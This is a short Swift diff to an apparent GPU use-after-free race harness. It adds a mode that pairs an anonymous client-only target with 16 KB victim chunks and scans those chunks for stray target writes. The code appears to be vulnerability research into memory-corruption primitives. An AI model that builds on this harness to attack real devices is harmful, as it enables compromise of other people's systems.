@@ -434,6 +434,10 @@ final class GPURaceHarness: ObservableObject {
     // client dies the host unlinks it and allocates 16 KB victim chunks.
     func runUAFB11() { runUAF(mode: 3) }
 
+    // B1.2: anonymous client-only target + 16 KB victim chunks. No file cache,
+    // so a miss points at in-flight page retention rather than allocator.
+    func runUAFB12() { runUAF(mode: 4) }
+
     private func runUAF(mode: UInt32) {
         guard !running else { return }
         running = true
@@ -558,10 +562,10 @@ final class GPURaceHarness: ObservableObject {
                 } else {
                     self.emit("ERROR: victim pool mmap failed")
                 }
-            } else if mode == 3 {
-                if let tp = fileTargetPath {
-                    let ready = gpu_canary_get(gate, 2)
-                    self.emit("target_ready gate=0x\(String(ready, radix: 16))")
+            } else if mode == 3 || mode == 4 {
+                let ready = gpu_canary_get(gate, 2)
+                self.emit("target_ready gate=0x\(String(ready, radix: 16))")
+                if mode == 3, let tp = fileTargetPath {
                     unlink(tp)
                 }
                 chunks.reserveCapacity(chunkCount)
@@ -604,7 +608,7 @@ final class GPURaceHarness: ObservableObject {
                 } else {
                     self.emit("VERDICT: NO TARGET WRITE — split-buffer path failed")
                 }
-            } else if mode == 3 {
+            } else if mode == 3 || mode == 4 {
                 var foundAt = -1
                 for (i, p) in chunks.enumerated() {
                     let words = p.bindMemory(to: UInt32.self, capacity: chunkSize / 4)
